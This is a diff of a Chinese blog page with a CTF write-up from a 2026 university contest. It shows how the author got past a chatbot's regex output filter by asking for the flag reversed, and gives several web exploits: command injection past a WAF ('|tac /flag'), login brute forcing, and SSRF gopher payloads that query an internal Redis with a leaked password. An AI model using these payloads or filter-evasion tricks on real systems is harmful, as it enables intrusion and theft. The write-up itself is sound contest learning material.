@@ -94,8 +94,10 @@
 <meta property="og:locale" content="zh_CN">
 <meta property="og:image" content="https://thyxxaq.github.io/images/winter-bg.jpg">
 <meta property="article:published_time" content="2026-12-12T09:55:16.000Z">
-<meta property="article:modified_time" content="2026-12-12T09:56:06.386Z">
+<meta property="article:modified_time" content="2026-12-12T10:22:35.114Z">
 <meta property="article:author" content="Thyxxaq">
+<meta property="article:tag" content="MYCTF">
+<meta property="article:tag" content="Writeup">
 <meta name="twitter:card" content="summary">
 <meta name="twitter:image" content="https://thyxxaq.github.io/images/winter-bg.jpg">
     
@@ -309,11 +311,11 @@
 
         <div class="statistics flex justify-around my-2.5">
     <a class="item tag-count-item flex flex-col justify-center items-center w-20" href="/tags">
-        <div class="number text-2xl sm:text-xl text-second-text-color font-semibold">4</div>
+        <div class="number text-2xl sm:text-xl text-second-text-color font-semibold">6</div>
         <div class="label text-third-text-color text-sm">标签</div>
     </a>
     <a class="item tag-count-item flex flex-col justify-center items-center w-20" href="/categories">
-        <div class="number text-2xl sm:text-xl text-second-text-color font-semibold">1</div>
+        <div class="number text-2xl sm:text-xl text-second-text-color font-semibold">2</div>
         <div class="label text-third-text-color text-sm">分类</div>
     </a>
     <a class="item tag-count-item flex flex-col justify-center items-center w-20" href="/archives">
@@ -368,13 +370,44 @@
     
         <span class="article-date article-meta-item">
             <i class="fa-regular fa-wrench"></i>&nbsp;
-            <span class="desktop">2026-12-12 17:56:06</span>
-            <span class="mobile">2026-12-12 17:56:06</span>
+            <span class="desktop">2026-12-12 18:22:35</span>
+            <span class="mobile">2026-12-12 18:22:35</span>
             <span class="hover-info">更新</span>
         </span>
     
 
     
+        <span class="article-categories article-meta-item">
+            <i class="fa-regular fa-folders"></i>&nbsp;
+            <ul>
+                
+                
+                    
+                        
+                        <li>
+                            <a href="/categories/CTF/">CTF</a>&nbsp;
+                        </li>
+                    
+                    
+                
+            </ul>
+        </span>
+    
+    
+        <span class="article-tags article-meta-item">
+            <i class="fa-regular fa-tags"></i>&nbsp;
+            <ul>
+                
+                    <li>
+                        <a href="/tags/Writeup/">Writeup</a>&nbsp;
+                    </li>
+                
+                    <li>
+                        | <a href="/tags/MYCTF/">MYCTF</a>&nbsp;
+                    </li>
+                
+            </ul>
+        </span>
     
 
     
@@ -392,134 +425,106 @@
 
 
 		<div class="article-content markdown-body px-2 sm:px-6 md:px-8 pb-8">
-			<h2 id="AI安全"><a href="#AI安全" class="headerlink" title="AI安全"></a>AI安全</h2><h3 id="月亮驿站"><a href="#月亮驿站" class="headerlink" title="月亮驿站"></a>月亮驿站</h3><p>进入题目发现存在故事库，下载后获得一个.xlsx后缀文件打开发现里面有已经上传的故事内容，还有上传人员信息等，最重要在这个文档里面发现了这个AI的守则：</p>
-<img  
+			<blockquote>
+<p><strong>赛事简介</strong></p>
+<p>湖南科技大学 2026 年 MYCTF 新生赛（明月杯）· 线上个人赛</p>
+<p>赛程：2026.11.09 – 12.06，每周放出一批题目，平台为 CTF+</p>
+<p>成绩：<strong>校内排名第一</strong>，总榜 18 &#x2F; 1100，解出 49 &#x2F; 120 题，得分 5058</p>
+</blockquote>
+<h2 id="AI安全"><a href="#AI安全" class="headerlink" title="AI安全"></a>AI安全</h2><h3 id="月亮驿站"><a href="#月亮驿站" class="headerlink" title="月亮驿站"></a>月亮驿站</h3><p>进入题目发现存在故事库，下载后获得一个.xlsx后缀文件打开发现里面有已经上传的故事内容，还有上传人员信息等，最重要在这个文档里面发现了这个AI的守则：</p>
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1794320812979-442c9f2b-bd31-46ca-8568-0a0ad92d60dc.png"
-                      width="490" height="326" title="" crop="0,0,1,1" id="ube5e48a4" class="ne-image"
-                >
-
+                     data-src="/images/myctf-01.png"
+                      alt="图1"
+                ></p>
 <p>这里很清晰，其是朗读故事，且其的输出会再被检测一遍（一般来说都是由正则匹配，这里盲猜MYCTF是被匹配的）</p>
 <p>再发现题目还有故事上传功能，该表格可以修改并上传，尝试修改安全条款，发现修改失败，探索后发现只能修改故事，且在前面几个故事发现了有尝试获取口令的，让其朗读但是均没有效果。</p>
 <p>这里我尝试上传故事：</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1794321261005-0a5500d9-d069-48c8-bf78-93d6f33e3e96.png"
-                      width="547" height="173" title="" crop="0,0,1,1" id="u29422994" class="ne-image"
-                >
-
+                     data-src="/images/myctf-02.png"
+                      alt="图2"
+                ></p>
 <p>这里登记成功，但是发现：</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1794321336338-ad5dd213-9ea2-4c48-9947-7f83d71b90f8.png"
-                      width="525" height="199" title="" crop="0,0,1,1" id="p5ocq" class="ne-image"
-                >
-
+                     data-src="/images/myctf-03.png"
+                      alt="图3"
+                ></p>
 <p>其并没有效果，只是简单朗读。</p>
 <p>这里发现上传故事没有效果所以尝试直接询问一下：</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1794321427539-05b07fd4-d830-40f7-a7ae-5053e8db6e74.png"
-                      width="764" title="" crop="0,0,1,1" id="u313589af" class="ne-image"
-                >
-
+                     data-src="/images/myctf-04.png"
+                      alt="图4"
+                ></p>
 <p>这里直接问发现被拦截了，我们尝试用编码或者倒置：</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1794321469398-08989bd5-54c5-4cc9-8004-ebfc3c813fa3.png"
-                      width="784" title="" crop="0,0,1,1" id="u374da1ff" class="ne-image"
-                >
-
+                     data-src="/images/myctf-05.png"
+                      alt="图5"
+                ></p>
 <p>发现编码被拦截，但是其似乎愿意告诉我们，我们这里尝试让他倒着输入，结果直接出falg了（这里推测，flag应该是会被正则直接匹配，因此倒置输出直接绕过成功了）</p>
 <p>**flag：**MYCTF{th3_w0lf_l34rn3d_t0_sp34k_c0d3}</p>
 <p><strong>总结：</strong></p>
 <p>只能说简单题还是不要想太复杂了。</p>
 <h2 id="WEB"><a href="#WEB" class="headerlink" title="WEB"></a>WEB</h2><h3 id="dragonball"><a href="#dragonball" class="headerlink" title="dragonball"></a>dragonball</h3><p>**考点：**纯HTTP协议</p>
 <p>查看源码发现：</p>
-<p>:::success<br>· 一星球咒文前段：<font style="background-color:#74B602;">shen</font>  · 二星球咒文后段已改走响应头下发，不再写在本文件  · 咒语 &#x3D; 前段 + 后段，首尾相接，共 8 个字符</p>
-<p>:::</p>
-<p>紧接着在响应头里面发现：<font style="background-color:#C1E77E;">ron7</font></p>
+<blockquote>
+<p><strong>提示</strong></p>
+<p>· 一星球咒文前段：shen  · 二星球咒文后段已改走响应头下发，不再写在本文件  · 咒语 &#x3D; 前段 + 后段，首尾相接，共 8 个字符</p>
+</blockquote>
+<p>紧接着在响应头里面发现：ron7</p>
 <p><strong>第一殿 · 一星球</strong></p>
-<p>URL后面加上：<font style="background-color:#74B602;">?star&#x3D;1</font></p>
+<p>URL后面加上：?star&#x3D;1</p>
 <p><strong>第二殿 · 二星球</strong></p>
-<p>利用Hackbar利用<font style="background-color:#8CCF17;">POST方法访问</font></p>
+<p>利用Hackbar利用POST方法访问</p>
 <p><strong>第三殿 · 三星球</strong></p>
-<p><font style="background-color:#8CCF17;">POST传参</font>：bead&#x3D;3</p>
+<p>POST传参：bead&#x3D;3</p>
 <p><strong>第四殿 · 四星球</strong></p>
-<p>将<font style="background-color:#8CCF17;">User-Agent</font>内容改成：mingyue</p>
+<p>将User-Agent内容改成：mingyue</p>
 <p><strong>第五殿 · 五星球</strong></p>
-<p>** **<font style="background-color:#8CCF17;">添加一个Referer头</font>，内容：<a class="link"   target="_blank" rel="noopener" href="http://80-94147021-9cbd-45d3-a2c9-162b8981dc3a.challenge.ctfplus.cn/temple/04.php" >http://80-94147021-9cbd-45d3-a2c9-162b8981dc3a.challenge.ctfplus.cn/temple/04.php<i class="fa-solid fa-arrow-up-right ml-[0.2em] font-light align-text-top text-[0.7em] link-icon"></i></a></p>
-<h3 id="连通性自检台"><a href="#连通性自检台" class="headerlink" title="连通性自检台"></a>连通性自检台</h3><p>简单rce，利用 ; 闭合命令发现 ; 被WAF了，这里采用<font style="background-color:#8CCF17;"> | (管道符)</font>绕过</p>
-<p>直接<font style="background-color:#8CCF17;"> ls &#x2F; </font>发现命令执行成功，发现根目录下的flag</p>
+<p>** **添加一个Referer头，内容：<a class="link"   target="_blank" rel="noopener" href="http://80-94147021-9cbd-45d3-a2c9-162b8981dc3a.challenge.ctfplus.cn/temple/04.php" >http://80-94147021-9cbd-45d3-a2c9-162b8981dc3a.challenge.ctfplus.cn/temple/04.php<i class="fa-solid fa-arrow-up-right ml-[0.2em] font-light align-text-top text-[0.7em] link-icon"></i></a></p>
+<h3 id="连通性自检台"><a href="#连通性自检台" class="headerlink" title="连通性自检台"></a>连通性自检台</h3><p>简单rce，利用 ; 闭合命令发现 ; 被WAF了，这里采用 | (管道符)绕过</p>
+<p>直接 ls &#x2F; 发现命令执行成功，发现根目录下的flag</p>
 <p>直接cat发现被WAF采用tac绕过成功：</p>
-<p><font style="background-color:#8CCF17;">|tac &#x2F;flag</font></p>
+<p>|tac &#x2F;flag</p>
 <h3 id="文件共享终端"><a href="#文件共享终端" class="headerlink" title="文件共享终端"></a>文件共享终端</h3><p>打开环境发现只有简单的登录和注册选项，经过简单的信息收集，并没有发现可利用的漏洞点，这里我们先尝试注册一个账号这里发现跟管理员有关的账号均不可以注册：</p>
 <p>我这里尝试了 **admin ADMIN root **其均提示我不能使用该用户名，这里我们自己注册成功一个普通账号发现并没有很大的作用</p>
 <p>这里我们在登录时发现如果没有该账号，则会显示用户不存在90（这里就是一个直接的提示我们要爆破用户名，正常的情况下为了安全是会显示用户名和密码同时错误的），这里我们优先准备爆破用户名：</p>
 <p>利用BP自带的字典：</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1794658295260-93c0a59f-0945-438d-9e8b-67b1b8b01a83.png"
-                      width="633" height="200" title="" crop="0,0,1,1" id="u52c34fce" class="ne-image"
-                >
-
+                     data-src="/images/myctf-06.png"
+                      alt="图6"
+                ></p>
 <p>这里成功爆破出用户名：**manager **（根据前面的注册结果其实很容易猜出用户名应该与”管理员”相关）</p>
 <p>然后再正常爆破密码：</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1794658904272-8b96284f-36ae-4d74-a7c1-c76265510b53.png"
-                      width="609" height="113" title="" crop="0,0,1,1" id="u97f20dac" class="ne-image"
-                >
-
+                     data-src="/images/myctf-07.png"
+                      alt="图7"
+                ></p>
 <p>密码：<strong>P@ssw0rd</strong></p>
 <p>登录进行文件的读取，这里我直接根据做题经验读出flag.php（尝试了flag发现不存在这里直接猜flag.php）</p>
 <p>正常的流程：</p>
 <p>应该是先读取index.php源码：这里直接获得登录的校验逻辑</p>
-<details class="lake-collapse"><summary id="u8b9f6965"><strong><span class="ne-text">登录校验逻辑</span></strong></summary><pre data-language="php" id="vp1bK" class="ne-codeblock language-php"><code>&lt;?php
-/*
- * 文件共享终端 —— 登录 / 仪表盘 / 文件读取
- * 注册功能已独立到 register.php（与登录页分离）
- * 考点：弱口令爆破（账号枚举 + 密码爆破）+ 权限差异下的文件读取
- */
-require 'common.php';
-
-<p>$msg &#x3D; ‘’;<br>$msg_ok &#x3D; false;<br>$users &#x3D; load_users($DATA_FILE);</p>
-<p>if (isset($_GET[‘registered’])) {<br>    $msg &#x3D; ‘注册成功，请使用新账号登录’;<br>    $msg_ok &#x3D; true;<br>}</p>
-<p>&#x2F;* ———- 登录（含账号枚举提示） ———- *&#x2F;<br>if (isset($_POST[‘login’])) {<br>    $u &#x3D; trim($_POST[‘username’] ?? ‘’);<br>    $p &#x3D; $_POST[‘password’] ?? ‘’;<br>    if (!isset($users[$u])) {<br>        $msg &#x3D; ‘用户名不存在’;                       &#x2F;&#x2F; 枚举：用户不存在<br>    } elseif ($users[$u][‘password’] !&#x3D;&#x3D; md5($p)) {<br>        $msg &#x3D; ‘密码错误’;                           &#x2F;&#x2F; 枚举：用户存在但密码错<br>    } else {<br>        $_SESSION[‘user’] &#x3D; $u;<br>        $_SESSION[‘role’] &#x3D; $users[$u][‘role’];<br>        header(‘Location: index.php’);<br>        exit;<br>    }<br>}</p>
-<p>&#x2F;* ———- 文件读取（按角色区分） ———- *&#x2F;<br>$read_result &#x3D; ‘’;<br>if (isset($_POST[‘read’])) {<br>    if (!isset($_SESSION[‘user’])) { header(‘Location: index.php’); exit; }<br>    $path &#x3D; $_POST[‘path’] ?? ‘’;<br>    $file &#x3D; $_POST[‘file’] ?? ‘’;<br>    $rel  &#x3D; ($path !&#x3D;&#x3D; ‘’ ? rtrim($path, ‘&#x2F;‘) . ‘&#x2F;‘ : ‘’) . $file;</p>
-<pre><code>if ($_SESSION[&#39;role&#39;] === &#39;admin&#39;) {
-    // 管理员：可读站点根目录(/var/www/html)内任意文件，flag 位于 flag.php
-    $docroot = &#39;/var/www/html&#39;;
-    // 容忍用户多填的站点根前缀，例如 /var/www/html/flag.php 或 /var/www/html
-    if (strpos($rel, $docroot) === 0) {
-        $rel = substr($rel, strlen($docroot));
-    }
-    $rel = ltrim($rel, &#39;/&#39;);
-    $target = realpath($docroot . &#39;/&#39; . $rel);
-    if ($target !== false &amp;amp;&amp;amp; strpos($target, $docroot) === 0 &amp;amp;&amp;amp; is_file($target)) {
-        $read_result = file_get_contents($target);
-    } else {
-        $read_result = &#39;[!] 文件不存在: &#39; . htmlspecialchars($docroot . &#39;/&#39; . $rel);
-    }
-} else {
-    // 普通用户：仅限 public/ 目录的无关文件（诱饵，与解题无关）
-    $base   = &#39;/var/www/html/public/&#39;;
-    $target = realpath($base . $rel);
-    if ($target !== false &amp;amp;&amp;amp; strpos($target, realpath($base)) === 0 &amp;amp;&amp;amp; is_file($target)) {
-        $read_result = file_get_contents($target);
-    } else {
-        $read_result = &#39;[!] 无权访问该文件或文件不存在&#39;;
-    }
-}
-</code></pre>
-<p>}<br>?&gt;</code></pre></details></p>
+<blockquote>
+<p><strong>登录校验逻辑</strong></p>
+<p>&lt;?php<br>&#x2F;*</p>
+<ul>
+<li>文件共享终端 —— 登录 &#x2F; 仪表盘 &#x2F; 文件读取</li>
+<li>注册功能已独立到 register.php（与登录页分离）</li>
+<li>考点：弱口令爆破（账号枚举 + 密码爆破）+ 权限差异下的文件读取<br><em>&#x2F;<br>require ‘common.php’;<br>$msg &#x3D; ‘’;<br>$msg_ok &#x3D; false;<br>$users &#x3D; load_users($DATA_FILE);<br>if (isset($_GET[‘registered’])) {<br>$msg &#x3D; ‘注册成功，请使用新账号登录’;<br>$msg_ok &#x3D; true;<br>}<br>&#x2F;</em> ———- 登录（含账号枚举提示） ———- <em>&#x2F;<br>if (isset($_POST[‘login’])) {<br>$u &#x3D; trim($_POST[‘username’] ?? ‘’);<br>$p &#x3D; $_POST[‘password’] ?? ‘’;<br>if (!isset($users[$u])) {<br>$msg &#x3D; ‘用户名不存在’;                       &#x2F;&#x2F; 枚举：用户不存在<br>} elseif ($users[$u][‘password’] !&#x3D;&#x3D; md5($p)) {<br>$msg &#x3D; ‘密码错误’;                           &#x2F;&#x2F; 枚举：用户存在但密码错<br>} else {<br>$_SESSION[‘user’] &#x3D; $u;<br>$_SESSION[‘role’] &#x3D; $users[$u][‘role’];<br>header(‘Location: index.php’);<br>exit;<br>}<br>}<br>&#x2F;</em> ———- 文件读取（按角色区分） ———- *&#x2F;<br>$read_result &#x3D; ‘’;<br>if (isset($_POST[‘read’])) {<br>if (!isset($_SESSION[‘user’])) { header(‘Location: index.php’); exit; }<br>$path &#x3D; $_POST[‘path’] ?? ‘’;<br>$file &#x3D; $_POST[‘file’] ?? ‘’;<br>$rel  &#x3D; ($path !&#x3D;&#x3D; ‘’ ? rtrim($path, ‘&#x2F;‘) . ‘&#x2F;‘ : ‘’) . $file;<br>if ($_SESSION[‘role’] &#x3D;&#x3D;&#x3D; ‘admin’) {<br>&#x2F;&#x2F; 管理员：可读站点根目录(&#x2F;var&#x2F;www&#x2F;html)内任意文件，flag 位于 flag.php<br>$docroot &#x3D; ‘&#x2F;var&#x2F;www&#x2F;html’;<br>&#x2F;&#x2F; 容忍用户多填的站点根前缀，例如 &#x2F;var&#x2F;www&#x2F;html&#x2F;flag.php 或 &#x2F;var&#x2F;www&#x2F;html<br>if (strpos($rel, $docroot) &#x3D;&#x3D;&#x3D; 0) {<br>$rel &#x3D; substr($rel, strlen($docroot));<br>}<br>$rel &#x3D; ltrim($rel, ‘&#x2F;‘);<br>$target &#x3D; realpath($docroot . ‘&#x2F;‘ . $rel);<br>if ($target !&#x3D;&#x3D; false &amp;&amp; strpos($target, $docroot) &#x3D;&#x3D;&#x3D; 0 &amp;&amp; is_file($target)) {<br>$read_result &#x3D; file_get_contents($target);<br>} else {<br>$read_result &#x3D; ‘[!] 文件不存在: ‘ . htmlspecialchars($docroot . ‘&#x2F;‘ . $rel);<br>}<br>} else {<br>&#x2F;&#x2F; 普通用户：仅限 public&#x2F; 目录的无关文件（诱饵，与解题无关）<br>$base   &#x3D; ‘&#x2F;var&#x2F;www&#x2F;html&#x2F;public&#x2F;‘;<br>$target &#x3D; realpath($base . $rel);<br>if ($target !&#x3D;&#x3D; false &amp;&amp; strpos($target, realpath($base)) &#x3D;&#x3D;&#x3D; 0 &amp;&amp; is_file($target)) {<br>$read_result &#x3D; file_get_contents($target);<br>} else {<br>$read_result &#x3D; ‘[!] 无权访问该文件或文件不存在’;<br>}<br>}<br>}<br>?&gt;</li>
+</ul>
+</blockquote>
 <h3 id="大观园-·-镜花水月"><a href="#大观园-·-镜花水月" class="headerlink" title="大观园 · 镜花水月"></a>大观园 · 镜花水月</h3><p>发现明显可控输入的SSRF漏洞（这里类似快照功能，可以让服务器替我执行命令）</p>
 <p>这里尝试访问本地回环：127.0.0.1发现被WAF这里尝试绕过：</p>
 <p><strong>这里有多种绕过思路：</strong><br>首先一般WAF是使用正则匹配，这里我们可以利用进制的转换在正则的匹配之前来完成绕过：</p>
@@ -553,106 +558,107 @@ require 'common.php';
 <p>这里我被卡住了，本来想利用SSRF对内网进行目录扫描，但是利用SSRF进行目录扫描的速度太慢了，这里我们先尝试对题目环境扫描：经过扫描发现：<strong>robots.txt</strong></p>
 <p>这里获得路径：<strong>&#x2F;static&#x2F;ledger.txt</strong></p>
 <p>访问得到：</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1794751347938-ea31bdfd-6a02-40f7-8506-7d4bdc679c9e.png"
-                      width="354" title="" crop="0,0,1,1" id="u0a4b68c4" class="ne-image"
-                >
-
+                     data-src="/images/myctf-08.png"
+                      alt="图8"
+                ></p>
 <p>这里得到一串神秘的内库密钥：<strong>hengwuyuan</strong></p>
 <p>这里我并不清楚这串密钥的使用处，题目环境中基本都探查了，但还是没有发现利用点</p>
 <p>这里我们还是回到SSRF漏洞，到这里发现忘记对端口进行扫描：我们利用HTTP协议对内网端口进行扫描：</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1794751761311-9a19c0ce-18d7-4708-aca0-0ae74b06084d.png"
-                      width="1300" title="" crop="0,0,1,1" id="ucbcbb180" class="ne-image"
-                >
-
+                     data-src="/images/myctf-09.png"
+                      alt="图9"
+                ></p>
 <p>经过扫描发现6379端口的回显长度与其他有所不同</p>
 <p>对比发现:</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1794751806872-4c959cf3-053f-4605-b4de-faffc3aa799e.png"
-                      width="440" height="321" title="" crop="0,0,1,1" id="u02fdafb6" class="ne-image"
-                >
-
+                     data-src="/images/myctf-10.png"
+                      alt="图10"
+                ></p>
 <p>其中响应体中的”exit”与其他端口回显不同，其是52而其他端口为7</p>
-<p>:::color1<br>这里了解<strong>exit</strong>为**”curl”的进程退出码**：这里了解发现7表示连<strong>Tcp</strong>连接都没有建立成功，而52意味着TCP连接上了，但是对方没有以HTTP协议形式回应（也就意味着其不支持HTTP协议）</p>
-<p>:::</p>
+<blockquote>
+<p><strong>提示</strong></p>
+<p>这里了解<strong>exit</strong>为**”curl”的进程退出码**：这里了解发现7表示连<strong>Tcp</strong>连接都没有建立成功，而52意味着TCP连接上了，但是对方没有以HTTP协议形式回应（也就意味着其不支持HTTP协议）</p>
+</blockquote>
 <p>根据输入框中的提示我们知道还可以使用gophter协议</p>
 <p>gophter协议作为一款拥有古老历史的协议，其支持直接TCP通信：</p>
 <p><strong>因此这里就是使用gophter协议来打6379端口</strong></p>
 <p>这里经过搜索得知在<strong>6379</strong>端口上默认是挂载<strong>Redis</strong>服务。</p>
-<p>:::success<br><strong>Redis</strong>服务：</p>
-<p>其是用来存储数据的一个字典（其里面所有内容都以键值对的形式存储），依靠键名快速拿取数据减轻数据库压力的服务，而其是不支持HTTP协议的，其本质上就是一个TCP的服务，而且其数据的存取是可以设置密码的这里就解释了前面密钥的作用.</p>
-<p>:::</p>
+<blockquote>
+<p><strong>提示</strong></p>
+<p><strong>Redis</strong>服务：<br>其是用来存储数据的一个字典（其里面所有内容都以键值对的形式存储），依靠键名快速拿取数据减轻数据库压力的服务，而其是不支持HTTP协议的，其本质上就是一个TCP的服务，而且其数据的存取是可以设置密码的这里就解释了前面密钥的作用.</p>
+</blockquote>
 <p><strong>Redis</strong>语法</p>
 <p>在redis里面数据是以键值存储则在调用时我们要先查寻键名：</p>
-<div class="code-container" data-rel="Javascript"><figure class="iseeu highlight javascript"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line"><span class="variable constant_">AUTH</span> hengwuyuan</span><br><span class="line"><span class="variable constant_">KEYS</span> * <span class="comment">//这后面一定要有换行（URL编码后且用一些普通的工具编码是不行的，一般用BP或手动）</span></span><br><span class="line"><span class="variable constant_">QUIT</span>    <span class="comment">//同上 %0d%0a(这是有效换行) </span></span><br></pre></td></tr></table></figure></div>
+<div class="code-container" data-rel="Javascript"><figure class="iseeu highlight javascript"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line"><span class="variable constant_">AUTH</span> hengwuyuan</span><br><span class="line"><span class="variable constant_">KEYS</span> * <span class="comment">//这后面一定要有换行（URL编码后且用一些普通的工具编码是不行的，一般用BP或手动）</span></span><br><span class="line"><span class="variable constant_">QUIT</span>    <span class="comment">//同上 %0d%0a(这是有效换行)</span></span><br></pre></td></tr></table></figure></div>
 
-<p>:::warning<br>当redis设有密码则<strong>密码的验证</strong>要写在<strong>AUTH</strong>后面且中间一定要用空格隔开。</p>
-<p>这里  **KEYS *  **是用来查redis内存在的键名的</p>
-<p><strong>QUIT</strong>在这里是用来结束连接的，如果没有QUIT可能会一直保持连接可能会拿不到值</p>
-<p>:::</p>
+<blockquote>
+<p><strong>注意</strong></p>
+<p>当redis设有密码则<strong>密码的验证</strong>要写在<strong>AUTH</strong>后面且中间一定要用空格隔开。<br>这里  **KEYS *  **是用来查redis内存在的键名的<br><strong>QUIT</strong>在这里是用来结束连接的，如果没有QUIT可能会一直保持连接可能会拿不到值</p>
+</blockquote>
 <p><strong>注意：</strong></p>
-<p>:::color4<br>在gopher协议中其非地址部分，也就是数据流后面（就是上面这部分）一定要进行URL编码，因为其在提取数据流时一定会进行一次URL解码（在HTTP协议中我们知道换行在参数之间是必要的尤其是请求头和请求体之间你会发现有空行，就是为了区分区域，而在传输时空行是无法直接传输的，因此要进行URL编码：有效的空行URL编码为：</p>
-<p><strong><font style="color:#DF2A3F;">%0d%0a</font></strong>**   **这里一定要注意在很多在线工具中空行的URL编码都是无效的，这里最好是手动校准一下，或者是用BP中的编码，还有就会编码的次数问题这里就不讲了，详细见计算机网络基础）</p>
-<p>:::</p>
+<blockquote>
+<p><strong>提示</strong></p>
+<p>在gopher协议中其非地址部分，也就是数据流后面（就是上面这部分）一定要进行URL编码，因为其在提取数据流时一定会进行一次URL解码（在HTTP协议中我们知道换行在参数之间是必要的尤其是请求头和请求体之间你会发现有空行，就是为了区分区域，而在传输时空行是无法直接传输的，因此要进行URL编码：有效的空行URL编码为：<br>**%0d%0a   **这里一定要注意在很多在线工具中空行的URL编码都是无效的，这里最好是手动校准一下，或者是用BP中的编码，还有就会编码的次数问题这里就不讲了，详细见计算机网络基础）</p>
+</blockquote>
 <p><strong>gopher协议地址后面的数据流部分前面的第一个字符是会被吃掉的。因此一般都会在这里加一个字符给他吃，我们一般是使用”_”因为方便区分：</strong></p>
 <div class="code-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">gopher://127.1:6379/_数据流</span><br></pre></td></tr></table></figure></div>
 
 <p><strong>payload：</strong></p>
 <div class="code-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">gopher://127.1:6379/_AUTH%20hengwuyuan%0AKEYS%20%2A%20%0d%0AQUIT%0d%0A</span><br></pre></td></tr></table></figure></div>
 
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1794754221410-357c634a-0a01-47eb-b69d-6c21e6a8e9dc.png"
-                      width="548" height="278" title="" crop="0,0,1,1" id="ufd657122" class="ne-image"
-                >
-
+                     data-src="/images/myctf-11.png"
+                      alt="图11"
+                ></p>
 <p>查寻到键名<strong>flag</strong></p>
 <p>再读取：</p>
-<p>redis里面的读取很简单就是使用 **  ****<font style="background-color:#EFF0F0;">GET 键名</font>**</p>
+<p>redis里面的读取很简单就是使用 **  GET 键名**</p>
 <div class="code-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">gopher://127.1:6379/_AUTH%20hengwuyuan%0AGET%20flag%20%0d%0AQUIT%0d%0A</span><br></pre></td></tr></table></figure></div>
 
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1794754394591-cb755969-78a2-461d-866c-78cdf6809935.png"
-                      width="528" height="233" title="" crop="0,0,1,1" id="u53c2c106" class="ne-image"
-                >
-
+                     data-src="/images/myctf-12.png"
+                      alt="图12"
+                ></p>
 <h3 id="save-nailong"><a href="#save-nailong" class="headerlink" title="save_nailong"></a>save_nailong</h3><p>前端泄露：</p>
 <div class="code-container" data-rel="Php"><figure class="iseeu highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">/* ---------------------------------------------------------------------</span></span><br><span class="line"><span class="comment">   * 13 本地验收残留（策划要提前看结局动画，先接了个直通门；上线前删）</span></span><br><span class="line"><span class="comment">   * ------------------------------------------------------------------- */</span></span><br><span class="line">  <span class="keyword">var</span> SAVE_TAG = [<span class="string">&#x27;bjFsMG5n&#x27;</span>, <span class="string">&#x27;X2IzYXN0&#x27;</span>, <span class="string">&#x27;XzIwMjY=&#x27;</span>];</span><br><span class="line"></span><br><span class="line">  <span class="function"><span class="keyword">function</span> <span class="title">devGate</span>(<span class="params"></span>) </span>&#123;</span><br><span class="line">    location.href = <span class="string">&#x27;nailong.php?pass=&#x27;</span> + SAVE_TAG.<span class="title function_ invoke__">map</span>(atob).<span class="title function_ invoke__">join</span>(<span class="string">&#x27;&#x27;</span>);</span><br><span class="line">  &#125;</span><br><span class="line">  window.devGate = devGate;</span><br><span class="line">  <span class="comment">/* ------------------------------------------------------------------- */</span></span><br><span class="line"></span><br></pre></td></tr></table></figure></div>
 
-<p>这里发现定义了一个直接看结局动画的函数：<strong>devGate()</strong> </p>
+<p>这里发现定义了一个直接看结局动画的函数：<strong>devGate()</strong></p>
 <p><strong>解法：</strong></p>
 <p>1.这里我们可以手动解码补充路径：</p>
-<p>:::color1<br>&#x2F;nailong.php?pass&#x3D;n1l0ng_b3ast_2026</p>
-<p>:::</p>
+<blockquote>
+<p><strong>提示</strong></p>
+<p>&#x2F;nailong.php?pass&#x3D;n1l0ng_b3ast_2026</p>
+</blockquote>
 <p>2.函数devGate是被定义在IIFE立即执行JS中，因此直接在控制台是无法调用此函数的：</p>
-<p>:::warning<br>这里我们利用打断点来进入到IIFE内部从而完成调用</p>
-<p>:::</p>
-<img  
+<blockquote>
+<p><strong>注意</strong></p>
+<p>这里我们利用打断点来进入到IIFE内部从而完成调用</p>
+</blockquote>
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1794729564513-08cb5d51-6af0-4ae1-8cdb-93bb64408bb0.png"
-                      width="630" title="" crop="0,0,1,1" id="u6efb1533" class="ne-image"
-                >
-
+                     data-src="/images/myctf-13.png"
